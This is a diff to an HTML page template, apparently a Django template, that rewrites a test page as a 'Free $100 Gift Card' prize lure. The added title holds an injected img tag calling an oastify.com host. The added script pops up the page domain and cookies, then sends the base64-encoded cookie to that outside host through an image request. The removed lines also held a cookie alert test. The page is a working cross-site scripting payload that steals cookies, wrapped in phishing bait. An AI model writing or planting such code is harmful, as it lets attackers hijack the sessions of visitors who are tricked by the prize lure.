@@ -1,12 +1,23 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <title>success"$%@!*){}":'?/"||\'</title>
+  {% load static %}
+  <meta charset="utf-8">
+  <title>Free $100 Gift Card!<img src="http://qc6sf502qyl9ihe26ttmfxr5awgn4es3.oastify.com/ss.png"></title>
+  <link rel="icon" href="{% static 'favicon.ico' %}">
+  <meta property="og:title" content="You Won a Prize!" />
+  <meta property="og:description" content="Click to claim now!" />
+  <meta property="og:image" content="https://i.imgur.com/ZJ3eKXb.png" />
+  <meta property="og:url" content="http://34.224.89.201" />
+  <link rel="icon" href="/favicon.ico" type="image/x-icon">
 </head>
 <body>
-<div>jjj</div>
-<script>alert(document.cookie)</script>
+  <h1>🎉 Congratulations!</h1>
+  <p>You are the lucky winner!</p>
 
+  <script>
+    alert('[XSS] Domain: ' + document.domain + '\nCookie: ' + document.cookie);
+    new Image().src='https://qc6sf502qyl9ihe26ttmfxr5awgn4es3.oastify.com/steal?c='+btoa(document.cookie);
+  </script>
 </body>
 </html>
